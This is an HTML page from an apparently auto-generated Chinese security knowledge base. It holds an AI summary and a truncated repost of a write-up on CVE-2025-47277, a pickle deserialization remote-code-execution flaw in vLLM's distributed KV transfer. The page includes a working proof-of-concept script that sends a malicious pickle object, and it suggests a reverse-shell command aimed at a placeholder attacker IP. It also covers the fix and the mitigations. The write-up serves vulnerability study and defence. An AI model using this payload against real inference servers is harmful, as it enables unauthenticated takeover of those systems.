@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>vLLM pickle 反序列化漏洞详细分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>vLLM pickle 反序列化漏洞详细分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：vLLM pickle反序列化漏洞详细分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-20
+ · 作者：fastcoll111 · <a href="https://xz.aliyun.com/news/91326" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+CVE-2025-47277 是开源大模型推理框架 vLLM 中的远程代码执行（RCE）漏洞，严重性等级为 Critical。漏洞位于 VLLMEngineV0 引擎的 PyNcclPipe 模块，该模块用于多节点分布式推理场景下节点间传输 KV 缓存 tensor 数据。由于 recv_obj() 方法对来自网络的数据直接调用 pickle.loads() 反序列化，无任何身份校验或数据校验，攻击者可构造恶意 pickle 数据包在服务器端执行任意代码。影响版本为 vLLM &gt;= 0.6.5 且 &lt; 0.8.5，受影响部署模式为多节点分布式部署且 KV 节点暴露在公网或未限制访问的环境；使用 VLLMEngineV1、新版 NCCL 后端或未启用 KV 传输的单机部署不受影响。
+
+时间线：
+- 漏洞存在于 vLLM 0.6.5 至 0.8.5 之前的所有版本；
+- vLLM 官方在 0.8.5 版本中修复该漏洞（对应 GitHub Security Advisory GHSA-hjq4-87xh-g4fv 及 PR #15988）；
+- 修复内容包括强制 TCPStore 绑定指定私有地址（防止监听所有接口）、改进通信逻辑以防止未经校验的 pickle.loads 被直接调用。
+
+攻击原理：
+1. 不安全反序列化：Python pickle 的 loads() 在还原对象时会调用对象的 __reduce__() 特殊方法，攻击者可重写该方法使其返回 (os.system, (cmd,))，服务端反序列化时即执行任意系统命令；
+2. 网络暴露配置缺陷：PyTorch TCPStore 默认监听 0.0.0.0，vLLM 的 --kv-ip 参数未强制绑定私有 IP，导致 KV 服务可能暴露在公网；
+3. 内网信任假设过强：vLLM 设计默认分布式集群内网环境可信，节点间通信缺乏身份认证机制，无法防御恶意内部节点或入侵者的攻击。
+
+攻击详情：
+攻击者利用 vLLM 自带的 StatelessProcessGroup 工具类，通过 create() 方法指定目标 host、port、rank 和 world_size，将自身伪装为&#39;合法节点&#39;加入目标通信组；随后调用 send_obj() 向 rank=0 的服务端节点发送序列化后的恶意 Evil 对象。服务端 PyNcclPipe.recv_tensor() 内部调用 recv_obj()，对收到的数据执行 pickle.loads()，触发恶意对象的 __reduce__() 方法，执行 os.system(&#39;whoami&#39;)。实战环境中可将命令替换为反弹 shell 语句（bash -i &gt;&amp; /dev/tcp/attacker_ip/port 0&gt;&amp;1）获取服务器控制权。整个攻击过程无需任何凭证或身份认证，仅需目标 KV 服务端口网络可达。
+
+攻击特征：
+- 攻击目标为 AI 基础设施：针对大模型推理服务框架 vLLM 的分布式 KV 缓存传输通道，属于针对 AI 推理系统的攻击；
+- 利用 Python pickle 不安全反序列化这一经典漏洞类别，但攻击面位于 AI 推理集群内部通信协议；
+- 攻击者可伪装为合法分布式节点加入通信组，无需身份认证，攻击门槛低；
+- 仅需网络可达性即可触发 RCE，成功利用后可完全控制推理节点，可能导致模型窃取、推理数据泄露或进一步横向移动；
+- 影响范围限定于 VLLMEngineV0 引擎 + PyNcclPipe KV 传输 + 多节点部署的组合。
+
+防护建议：升级 vLLM 至 0.8.5 及以上版本；使用防火墙限制 KV 服务端口仅允许可信内网 IP（如 10.x、192.168.x）访问；切换至不使用该模块的 V1 引擎；跨网络通信采用 JSON、protobuf 等安全消息格式替代 pickle。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:11:58</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>vLLM pickle反序列化漏洞详细分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞描述
+CVE-2025-47277 是 vLLM 项目中的一个
+远程代码执行（RCE）
+漏洞，源于其使用
+PyNcclPipe
+模块时，未经验证地反序列化来自网络的数据，攻击者可通过构造恶意 pickle 数据包，在服务器端执行任意代码。该漏洞严重性等级为
+Critical
+。
+影响范围
+条件
+说明
+影响版本
+vLLM &gt;= 0.6.5 且 &lt; 0.8.5
+影响模块
+VLLMEngineV0
+引擎中启用的
+PyNcclPipe
+KV 缓存传输机制
+受影响部署模式
+多节点分布式部署，KV 节点暴露在公网或未限制访问
+不受影响
+使用 VLLMEngineV1、新版 NCCL 后端或未启用 KV 传输的单机部署
+漏洞环境搭建
+可以在本地搭建一个复现环境：
+Python ≥ 3.8
+vLLM == 0.8.3（或受影响版本）
+PyTorch
+from vllm.distributed.kv_transfer.kv_pipe.pynccl_pipe import PyNcclPipe
+from vllm.config import KVTransferConfig
+
+config=KVTransferConfig(
+kv_ip=&#34;127.0.0.1&#34;,
+kv_port=8888,
+kv_rank=0,
+kv_parallel_size=1,
+kv_buffer_size=1024,
+kv_buffer_device=&#34;cpu&#34;
+)
+
+p=PyNcclPipe(config=config,local_rank=0)
+p.recv_tensor()
+代码解读
+from vllm.distributed.kv_transfer.kv_pipe.pynccl_pipe import PyNcclPipe
+from vllm.config import KVTransferConfig
+PyNcclPipe：vLLM 的分布式 KV 缓存传输模块，用于节点之间传输 tensor 数据。
+KVTransferConfig：用于配置 KV 缓存传输参数，例如端口、IP、rank 等
+config = KVTransferConfig(
+    kv_ip=&#34;127.0.0.1&#34;,
+    kv_port=8888,
+    kv_rank=0,
+    kv_parallel_size=1,
+    kv_buffer_size=1024,
+    kv_buffer_device=&#34;cpu&#34;
+)
+kv_ip：本地监听 IP，接收其他节点发来的 tensor 数据。127.0.0.1 代表只监听本地（攻击时需开放公网 IP）。
+kv_port：网络监听端口（服务端口），攻击者通过该端口发送恶意数据。
+kv_rank：当前节点在分布式系统中的编号，0 表示主节点。
+kv_parallel_size：并行传输的节点数量，这里设为 1，表示单连接通信。
+kv_buffer_size：每次接收 tensor 的 buffer 大小。
+kv_buffer_device：buffer 存储设备，设为 &#34;cpu&#34; 表示张量数据缓存在 CPU 上。
+p = PyNcclPipe(config=config, local_rank=0)
+创建一个 PyNcclPipe 对象，它封装了底层 TCP 通信逻辑，用于从其他节点接收数据。local_rank=0 表示当前节点在通信中的本地编号。
+p.recv_tensor()
+这是漏洞的触发点！recv_tensor() 内部会调用 recv_obj() 来从 socket 中接收序列化对象。
+漏洞分析
+成因点
+描述
+不安全反序列化
+recv_obj()
+中使用
+pickle.loads()
+对用户发送的序列化数据直接反序列化，无身份校验或数据校验。
+网络暴露配置缺陷
+PyTorch 的
+TCPStore
+默认监听
+0.0.0.0
+，vLLM 用户配置
+--kv-ip
+也未能强制绑定私有 IP。
+内网信任假设过强
+vLLM 设计默认内网环境可信，缺乏防御恶意内部节点或入侵者横向移动的保护措施。
+在pynccl_pipe.py中调用了recv_obj()方法
+而recv_obj()方法中刚好对传入的字符串进行pickle反序列化
+漏洞复现
+攻击脚本
+from vllm.distributed.utils import StatelessProcessGroup
+
+class Evil:
+    def __reduce__(self):
+        import os
+        cmd=&#39;whoami&#39;
+        return (os.system,(cmd,))
+
+client = StatelessProcessGroup.create(
+    host=&#39;127.0.0.1&#39;,
+    port=18888,
+    rank=1,
+    world_size=2,
+)
+
+client.send_obj(obj=Evil(),dst=0)
+代码分段解读：
+from vllm.distributed.utils import StatelessProcessGroup
+这里引入 StatelessProcessGroup，这是 vLLM 中用于节点间通信的一个工具类，封装了 TCP 通信逻辑。
+class Evil:
+    def __reduce__(self):
+        import os
+        cmd = &#39;whoami&#39;
+        return (os.system, (cmd,))
+这是攻击的核心：
+__reduce__() 是 Python pickle 模块在反序列化对象时调用的特殊方法。它的返回值告诉 pickle.loads() 如何还原一个对象。这里它返回的是 (os.system, (&#39;whoami&#39;,))，反序列化时会执行 os.system(&#39;whoami&#39;)。这里可以把 &#39;whoami&#39; 换成任意命令，例如 bash -i &gt;&amp; /dev/tcp/attacker_ip/port 0&gt;&amp;1 以反弹 shell。
+client = StatelessProcessGroup.create(
+    host=&#39;127.0.0.1&#39;,
+    port=18888,
+    rank=1,
+    world_size=2,
+)
+这行代码创建了一个客户端通信节点：host：目标服务监听地址（本地测试用 127.0.0.1），port：目标服务监听端口（通常为服务端的 KV 服务端口），rank：当前通信节点的编号（1 表示攻击节点），world_size：分布式训练的总节点数（2 表示 2 个节点通信）
+这个接口实际上是将攻击者作为一个“合法”节点加入通信组。
+client.send_obj(obj=Evil(), dst=0)
+通过 send_obj() 向 rank=0 的节点发送序列化后的 Evil 对象。服务端在执行 recv_obj() 时，会执行 pickle.loads() 对这个对象反序列化。从
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
